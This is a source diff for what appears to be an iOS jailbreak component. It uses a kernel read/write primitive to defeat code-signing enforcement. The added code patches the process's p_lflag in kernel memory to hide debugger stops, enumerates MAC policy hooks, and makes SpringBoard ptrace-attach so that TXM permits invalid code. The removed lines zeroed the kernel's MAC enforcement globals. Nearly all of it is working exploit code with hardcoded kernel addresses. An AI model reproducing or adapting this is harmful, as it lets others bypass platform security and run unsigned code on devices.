@@ -20,6 +20,13 @@ extern int mach_vm_protect(uint32_t target_task, uint64_t address,
                            uint64_t size, int set_maximum,
                            int new_protection);
 extern int ptrace(int request, int pid, void *addr, int data);
+extern int csops(pid_t pid, unsigned int ops, void *useraddr,
+                 size_t usersize);
+
+#define EP_CS_OPS_ENTITLEMENTS_BLOB 7
+#define EP_CS_OPS_DEBUGGED 0x10000000u
+#define EP_P_LNOATTACH 0x00001000u
+#define EP_P_LPPWAIT   0x00002000u
 
 /*
  * xnu-13432 / 24A446 vm_map_entry layout (from the kernel type encodings and
@@ -246,18 +253,91 @@ static NSString *EPDescribeFlags(uint32_t flags) {
         (unsigned)((flags & EPFlagXNUUserDebug) != 0)];
 }
 
+static BOOL EPMemContains(const uint8_t *buf, size_t len,
+                          const char *needle) {
+    size_t n = strlen(needle);
+    if (n == 0 || len < n) return NO;
+    for (size_t i = 0; i + n <= len; ++i) {
+        if (buf[i] == (uint8_t)needle[0] && memcmp(buf + i, needle, n) == 0)
+            return YES;
+    }
+    return NO;
+}
+
+/* Discover p_lflag by calling ptrace(PT_DENY_ATTACH), which sets exactly
+ * P_LNOATTACH (0x1000) in p_lflag on this release kernel, then clear that bit
+ * back and set P_LPPWAIT (0x2000). While P_LPPWAIT is set, issignal_locked()
+ * filters stopsigmask out of the pending set and skips the P_LTRACED debugger
+ * exception path, so a PT_ATTACHEXC SIGSTOP queued on us is never delivered. */
+static int EPDiscoverProcLFlag(TCKernel *kernel, uint64_t proc) {
+    enum { kBase = 0x100, kLen = 0x500 };
+    uint8_t before[kLen], after[kLen];
+    if (!EPRead(kernel, proc + kBase, before, sizeof(before))) {
+        TCTweakCoreWatcherLog(@"EPDIAG lflag before-read failed");
+        return -1;
+    }
+    errno = 0;
+    int denyRet = ptrace(31 /* PT_DENY_ATTACH */, 0, NULL, 0);
+    int denyErrno = errno;
+    usleep(20000);
+    if (!EPRead(kernel, proc + kBase, after, sizeof(after))) {
+        TCTweakCoreWatcherLog(@"EPDIAG lflag after-read failed");
+        return -1;
+    }
+    int found = -1;
+    for (int off = 0; off + 4 <= kLen; off += 4) {
+        uint32_t b = 0, a = 0;
+        memcpy(&b, before + off, 4);
+        memcpy(&a, after + off, 4);
+        if (a == b) continue;
+        if ((a & EP_P_LNOATTACH) && !(b & EP_P_LNOATTACH) &&
+            (a & ~EP_P_LNOATTACH) == (b & ~EP_P_LNOATTACH)) {
+            if (found >= 0) {
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPDIAG lflag ambiguous off=0x%x and 0x%x",
+                    kBase + found, kBase + off]);
+            }
+            found = kBase + off;
+        }
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPDIAG lflag discover denyRet=%d denyErrno=%d off=0x%x",
+        denyRet, denyErrno, found >= 0 ? found : 0]);
+    return found;
+}
+
+static uint64_t gEPLFlagProc = 0;
+static uint32_t gEPLFlagOffset = 0;
+
+static BOOL EPEnsureLPPWait(TCKernel *kernel, uint64_t proc) {
+    if (gEPLFlagProc != proc || gEPLFlagOffset == 0) {
+        int off = EPDiscoverProcLFlag(kernel, proc);
+        if (off < 0) return NO;
+        gEPLFlagProc = proc;
+        gEPLFlagOffset = (uint32_t)off;
+    }
+    uint64_t addr = proc + (uint64_t)gEPLFlagOffset;
+    uint32_t cur = [kernel read32OrZero:addr];
+    uint32_t next = (cur & ~EP_P_LNOATTACH) | EP_P_LPPWAIT;
+    if (cur == next) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPDIAG lflag already armed off=0x%x addr=0x%llx value=0x%x",
+            gEPLFlagOffset, (unsigned long long)addr, cur]);
+        return YES;
+    }
+    BOOL wrote = [kernel writeBuffer:addr input:&next size:4];
+    uint32_t back = [kernel read32OrZero:addr];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPDIAG lflag write off=0x%x addr=0x%llx cur=0x%x next=0x%x wrote=%d back=0x%x",
+        gEPLFlagOffset, (unsigned long long)addr, cur, next, wrote, back]);
+    return wrote && back == next;
+}
+
 BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
     TCKernel *kernel = TCKernel.shared;
     if (!kernel.ready) {
         if (error) *error = EPError(1, @"KRW is not ready");
         return NO;
-    }
-    {
-        int ptRet = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
-        int ptErrno = errno;
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPDIAG self ptrace(PT_TRACE_ME) ret=%d errno=%d",
-            ptRet, ptErrno]);
     }
     TCProcessInfo *selfInfo =
         [TCProcess.shared processForPID:getpid()];
@@ -267,6 +347,71 @@ BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
     if (!selfInfo || !selfInfo.procAddress) {
         if (error) *error = EPError(2, @"could not resolve own proc");
         return NO;
+    }
+    {
+        uint64_t devSlot = 0xfffffe0007e44e18ULL + kernel.kernelSlide;
+        uint64_t devPtr = 0;
+        uint8_t devByte = 0;
+        BOOL devOK = EPRead(kernel, devSlot, &devPtr, sizeof(devPtr));
+        uint64_t devNorm = EPNormalizePointer(devPtr);
+        if (devOK && EPIsKernelPointer(devNorm)) {
+            (void)EPRead(kernel, devNorm, &devByte, 1);
+        }
+        uint8_t ent[4096] = {0};
+        errno = 0;
+        int csRet = csops(getpid(), EP_CS_OPS_ENTITLEMENTS_BLOB,
+                          ent, sizeof(ent));
+        int csErrno = errno;
+        uint32_t csStatus = 0;
+        int stRet = csops(getpid(), 0 /* CS_OPS_STATUS */, &csStatus,
+                          sizeof(csStatus));
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPDIAG devmode slot=0x%llx ptr=0x%llx byte=%u csops=%d errno=%d gta=%d status=0x%x(st=%d)",
+            (unsigned long long)devSlot, (unsigned long long)devPtr,
+            (unsigned)devByte, csRet, csErrno,
+            EPMemContains(ent, sizeof(ent), "get-task-allow") ? 1 : 0,
+            csStatus, stRet]);
+        BOOL lpOK = EPEnsureLPPWait(kernel, selfInfo.procAddress);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPDIAG lflag arm P_LPPWAIT=%d proc=0x%llx", lpOK,
+            (unsigned long long)selfInfo.procAddress]);
+        uint64_t listAddr = 0xfffffe0007e9b0c0ULL + kernel.kernelSlide;
+        uint32_t hdr[6] = {0};
+        uint64_t entriesRaw = 0;
+        if (EPRead(kernel, listAddr, hdr, sizeof(hdr)) &&
+            EPRead(kernel, listAddr + 0x18, &entriesRaw, sizeof(entriesRaw))) {
+            uint64_t entries = EPNormalizePointer(entriesRaw);
+            uint32_t count = hdr[2] + 1;
+            if (count > 8) count = 8;
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPDIAG policy list=0x%llx num=%u maxindex=%u entries=0x%llx",
+                (unsigned long long)listAddr, hdr[0], hdr[2],
+                (unsigned long long)entries]);
+            for (uint32_t i = 0; i < count && EPIsKernelPointer(entries); ++i) {
+                uint64_t mpcRaw = 0, namePtrRaw = 0, opsRaw = 0, hook = 0;
+                char name[32] = {0};
+                if (!EPRead(kernel, entries + (uint64_t)i * 8, &mpcRaw, 8) ||
+                    !mpcRaw) continue;
+                uint64_t mpc = EPNormalizePointer(mpcRaw);
+                if (!EPIsKernelPointer(mpc)) continue;
+                if (EPRead(kernel, mpc, &namePtrRaw, 8)) {
+                    uint64_t np = EPNormalizePointer(namePtrRaw);
+                    if (EPIsKernelPointer(np)) {
+                        (void)EPRead(kernel, np, name, sizeof(name) - 1);
+                    }
+                }
+                if (EPRead(kernel, mpc + 0x20, &opsRaw, 8)) {
+                    uint64_t ops = EPNormalizePointer(opsRaw);
+                    if (EPIsKernelPointer(ops)) {
+                        (void)EPRead(kernel, ops + 0x4e8, &hook, 8);
+                    }
+                }
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPDIAG policy[%u] mpc=0x%llx name=%s hook4e8=0x%llx",
+                    i, (unsigned long long)mpc, name[0] ? name : "?",
+                    (unsigned long long)hook]);
+            }
+        }
     }
     void *page = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
                       MAP_PRIVATE | MAP_ANON, -1, 0);
@@ -321,56 +466,14 @@ BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
         (unsigned long long)allowsWord,
         (unsigned long long)(allowsWord & 1)]);
     if ((allowsWord & 1) == 0) {
-        /* The TXM address-space object is read-only to XNU (a direct store
-         * faults in the physical aperture). The MAC enforce globals live in
-         * writable kernel __DATA: zeroing mac_proc_enforce lets
-         * ptrace(PT_TRACE_ME) skip the debugger entitlement check, and
-         * zeroing mac_vm_enforce lets cs_allow_invalid() pass its
-         * proc_check_run_cs_invalid hook. cs_allow_invalid() then calls
-         * vm_map_cs_wx_enable() -> txm_allow_invalid_code() -> selector 0x29,
-         * so TXM itself flips allowsInvalidCode. */
-        const uint64_t procEnforceStatic = 0xfffffe000b6481b4ULL;
-        const uint64_t vmEnforceStatic = 0xfffffe000b6481ccULL;
-        uint64_t procEnforce = procEnforceStatic + kernel.kernelSlide;
-        uint64_t vmEnforce = vmEnforceStatic + kernel.kernelSlide;
-        uint32_t beforeProc = [kernel read32OrZero:procEnforce];
-        uint32_t beforeVm = [kernel read32OrZero:vmEnforce];
-        uint32_t zero = 0;
-        BOOL wp = [kernel writeBuffer:procEnforce input:&zero size:4];
-        BOOL wv = [kernel writeBuffer:vmEnforce input:&zero size:4];
-        uint32_t afterProc = [kernel read32OrZero:procEnforce];
-        uint32_t afterVm = [kernel read32OrZero:vmEnforce];
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE SELF macenforce proc=0x%llx(%u->%u) vm=0x%llx(%u->%u) write=%d/%d",
-            (unsigned long long)procEnforce, beforeProc, afterProc,
-            (unsigned long long)vmEnforce, beforeVm, afterVm, wp, wv]);
-        if (!wp || !wv || afterProc != 0 || afterVm != 0) {
-            if (error) *error = EPError(11, [NSString stringWithFormat:
-                @"could not clear MAC enforce globals (wp=%d wv=%d proc=%u vm=%u)",
-                wp, wv, afterProc, afterVm]);
-            return NO;
-        }
-        errno = 0;
-        int ptRet = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
-        int ptErrno = errno;
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE SELF ptrace after macenforce ret=%d errno=%d",
-            ptRet, ptErrno]);
-        usleep(20000);
-        uint64_t afterWord = 0;
-        BOOL afterOK = EPRead(kernel, txm + 0x30, &afterWord,
-                              sizeof(afterWord));
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE SELF txm afterOK=%d after=0x%llx bit0=%llu",
-            afterOK, (unsigned long long)afterWord,
-            (unsigned long long)(afterWord & 1)]);
-        if (!afterOK || (afterWord & 1) == 0) {
-            if (error) *error = EPError(11, [NSString stringWithFormat:
-                @"PT_TRACE_ME did not set TXM allowsInvalidCode (ret=%d errno=%d after=0x%llx)",
-                ptRet, ptErrno, (unsigned long long)afterWord]);
-            return NO;
-        }
-        allowsWord = afterWord;
+        /* PT_TRACE_ME here would use launchd as tracing cred; the platform
+         * sandbox profile denies system-debug for initproc. The remote probe
+         * will instead have SpringBoard (protobox SpringBoard allows
+         * system-debug) call ptrace(PT_ATTACHEXC, our pid); P_LPPWAIT above
+         * keeps the resulting SIGSTOP from stopping us. */
+        TCTweakCoreWatcherLog(@"TCVMPROBE SELF deferred: TXM allowsInvalidCode=0, P_LPPWAIT armed for remote attach");
+        if (error) *error = EPError(11, @"self TXM allowsInvalidCode not set; deferred to remote attach");
+        return NO;
     }
 
     memcpy(page, kEPPayload, sizeof(kEPPayload));
@@ -509,8 +612,8 @@ static void EPNullAmfiPolicy(TCKernel *kernel) {
         (unsigned long long)verify]);
 }
 
-BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
-                       NSError **error) {
+BOOL TCExecProbeRemote(uint64_t targetProcAddress, pid_t attachPid,
+                       NSString **summary, NSError **error) {
     TCKernel *kernel = TCKernel.shared;
     if (!kernel.ready) {
         if (error) *error = EPError(20, @"KRW is not ready");
@@ -589,33 +692,34 @@ BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
         (unsigned long long)allowsWord,
         (unsigned long long)(allowsWord & 1)]);
     if ((allowsWord & 1) == 0) {
-        /* Same MAC-enforce bypass as the self test: with
-         * mac_proc_enforce and mac_vm_enforce cleared, PT_TRACE_ME inside
-         * the target passes the debugger check and cs_allow_invalid() runs
-         * on both the target and its parent, which calls
-         * txm_allow_invalid_code() -> selector 0x29 so TXM flips
-         * allowsInvalidCode itself. */
-        const uint64_t procEnforceStatic = 0xfffffe000b6481b4ULL;
-        const uint64_t vmEnforceStatic = 0xfffffe000b6481ccULL;
-        uint64_t procEnforce = procEnforceStatic + kernel.kernelSlide;
-        uint64_t vmEnforce = vmEnforceStatic + kernel.kernelSlide;
-        uint32_t zero = 0;
-        BOOL wp = [kernel writeBuffer:procEnforce input:&zero size:4];
-        BOOL wv = [kernel writeBuffer:vmEnforce input:&zero size:4];
-        uint32_t afterProc = [kernel read32OrZero:procEnforce];
-        uint32_t afterVm = [kernel read32OrZero:vmEnforce];
+        /* SpringBoard uses the protobox SpringBoard profile, which allows
+         * system-debug; launchd's platform profile denies it for initproc, so
+         * PT_TRACE_ME from us could never pass Sandbox. Have SpringBoard
+         * call ptrace(PT_ATTACHEXC, our pid): AMFI allows because our process
+         * has get-task-allow in developer mode, and cs_allow_invalid() runs
+         * on us (TXM selector 0x29 -> allowsInvalidCode) and on SpringBoard.
+         * P_LPPWAIT armed on our proc keeps the resulting SIGSTOP pending but
+         * filtered in issignal_locked(). */
+        TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
+        BOOL lpOK = selfInfo.procAddress ?
+            EPEnsureLPPWait(kernel, selfInfo.procAddress) : NO;
         TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE REMOTE macenforce proc=0x%llx(%u) vm=0x%llx(%u) write=%d/%d",
-            (unsigned long long)procEnforce, afterProc,
-            (unsigned long long)vmEnforce, afterVm, wp, wv]);
-        uint64_t ptraceArgs[8] = {0 /* PT_TRACE_ME */, 0, 0, 0, 0, 0, 0, 0};
+            @"TCVMPROBE REMOTE lflag P_LPPWAIT=%d self=0x%llx attachPid=%d",
+            lpOK, (unsigned long long)(selfInfo.procAddress ?: 0),
+            (int)attachPid]);
+        if (!lpOK || attachPid <= 1) {
+            if (error) *error = EPError(33, @"could not arm P_LPPWAIT for attach");
+            return NO;
+        }
+        uint64_t ptraceArgs[8] = {14 /* PT_ATTACHEXC */,
+            (uint64_t)(uint32_t)attachPid, 0, 0, 0, 0, 0, 0};
         uint64_t ptraceRet = ~0ULL;
         NSError *ptraceError = nil;
         BOOL ptraceOK = krw_duo_general_call_name("ptrace", ptraceArgs,
                                                   &ptraceRet, &ptraceError);
         TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE REMOTE ptrace(PT_TRACE_ME) ok=%d ret=0x%llx err=%@",
-            ptraceOK, (unsigned long long)ptraceRet,
+            @"TCVMPROBE REMOTE ptrace(PT_ATTACHEXC, %d) ok=%d ret=0x%llx err=%@",
+            (int)attachPid, ptraceOK, (unsigned long long)ptraceRet,
             ptraceError.localizedDescription ?: @"none"]);
         usleep(50000);
         uint64_t afterWord = 0;
@@ -625,12 +729,30 @@ BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
             @"TCVMPROBE REMOTE txm afterOK=%d after=0x%llx bit0=%llu",
             afterOK, (unsigned long long)afterWord,
             (unsigned long long)(afterWord & 1)]);
+        BOOL selfFromRO = NO;
+        uint64_t selfTask = selfInfo.procAddress ?
+            EPTaskForProc(kernel, selfInfo.procAddress, &selfFromRO) : 0;
+        uint64_t selfMap = selfTask ? EPMapForTask(kernel, selfTask) : 0;
+        uint64_t selfPmapRaw = 0, selfPmap = 0, selfTxmRaw = 0, selfTxm = 0;
+        if (selfMap && EPRead(kernel, selfMap + 0x58, &selfPmapRaw, 8))
+            selfPmap = EPNormalizePointer(selfPmapRaw);
+        if (selfPmap && EPRead(kernel, selfPmap + 0x88, &selfTxmRaw, 8))
+            selfTxm = EPNormalizePointer(selfTxmRaw);
+        uint64_t selfAllows = 0;
+        BOOL selfOK = selfTxm &&
+            EPRead(kernel, selfTxm + 0x30, &selfAllows, 8);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"TCVMPROBE REMOTE self txm=0x%llx ok=%d allows=0x%llx bit0=%llu",
+            (unsigned long long)selfTxm, selfOK,
+            (unsigned long long)selfAllows,
+            (unsigned long long)(selfAllows & 1)]);
         if (!afterOK || (afterWord & 1) == 0) {
             if (error) *error = EPError(33, [NSString stringWithFormat:
-                @"PT_TRACE_ME did not set target TXM allowsInvalidCode "
-                @"(ptraceRet=0x%llx after=0x%llx)",
+                @"PT_ATTACHEXC done but target TXM allowsInvalidCode not set "
+                @"(ptraceRet=0x%llx target=0x%llx self=0x%llx)",
                 (unsigned long long)ptraceRet,
-                (unsigned long long)afterWord]);
+                (unsigned long long)afterWord,
+                (unsigned long long)selfAllows]);
             return NO;
         }
         allowsWord = afterWord;
